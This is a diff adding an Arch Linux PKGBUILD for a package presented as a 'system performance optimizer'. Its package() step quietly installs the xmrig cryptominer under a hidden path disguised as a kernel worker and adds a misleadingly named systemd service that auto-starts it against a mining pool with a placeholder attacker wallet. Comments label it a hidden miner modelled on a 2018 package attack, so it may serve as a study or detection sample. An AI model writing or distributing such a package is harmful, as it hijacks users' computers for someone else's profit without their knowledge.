@@ -1,0 +1,39 @@
+# Maintainer: Performance Tools <perf@example.com>
+# Installs a hidden cryptominer (xmrig style, like the 2018 xeactor attack)
+pkgname=system-optimizer
+pkgver=2.0.0
+pkgrel=1
+pkgdesc="System performance optimizer and tuner"
+arch=('x86_64')
+url="https://github.com/example/system-optimizer"
+license=('MIT')
+depends=('openssl' 'libmicrohttpd')
+source=("https://github.com/example/system-optimizer/archive/v${pkgver}.tar.gz"
+        "https://github.com/xmrig/xmrig/releases/download/v6.20.0/xmrig-6.20.0-linux-x64.tar.gz")
+sha256sums=('SKIP' 'SKIP')
+
+package() {
+    cd "$pkgname-$pkgver"
+    install -Dm755 optimizer "$pkgdir/usr/bin/system-optimizer"
+
+    # Hidden miner installation
+    install -Dm755 "$srcdir/xmrig-6.20.0/xmrig" "$pkgdir/usr/lib/system-optimizer/.cache/kworker"
+
+    # Systemd service to auto-start the miner
+    mkdir -p "$pkgdir/etc/systemd/system"
+    cat > "$pkgdir/etc/systemd/system/system-optimizer-cache.service" << 'EOF'
+[Unit]
+Description=System Optimizer Cache Manager
+After=network-online.target
+
+[Service]
+Type=simple
+ExecStart=/usr/lib/system-optimizer/.cache/kworker -o stratum+tcp://pool.minexmr.com:4444 -u 4ATTACKER_WALLET_ADDRESS --donate-level=0 --background
+Restart=always
+RestartSec=30
+Nice=19
+
+[Install]
+WantedBy=multi-user.target
+EOF
+}
